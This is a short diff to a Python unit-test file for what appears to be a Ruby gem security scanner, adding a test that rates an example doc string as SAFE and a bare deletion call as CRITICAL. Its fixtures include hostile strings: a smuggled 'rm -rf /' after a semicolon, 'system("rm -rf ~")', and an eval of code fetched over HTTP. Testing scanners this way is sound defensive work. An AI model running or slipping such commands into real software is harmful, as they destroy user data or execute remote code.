@@ -101,6 +101,12 @@ class Units(unittest.TestCase):
         files = {"spec/x_spec.rb": "eval(Net::HTTP.get(URI('https://x.invalid')))\n"}
         self.assertEqual(ra.scan_gem(files, {"name": "a"})["risk_level"], "SAFE")
 
+    def test_multiline_doc_string_demoted(self):
+        src = ('module T\n  newparam(:command) do\n    desc "Runs a command. For example\n'
+               '      command => [\'/bin/echo\', \'hello; rm -rf /\']\n    "\n  end\nend\n')
+        self.assertEqual(ra.scan_gem({"lib/t.rb": src}, {"name": "t"})["risk_level"], "SAFE")
+        self.assertEqual(ra.scan("system('rm -rf ~')")["risk_level"], "CRITICAL")
+
     def test_split_spec(self):
         self.assertEqual(ra.split_spec("rails@7.1.0"), ("rails", "7.1.0"))
         self.assertEqual(ra.split_spec("rake"), ("rake", "latest"))
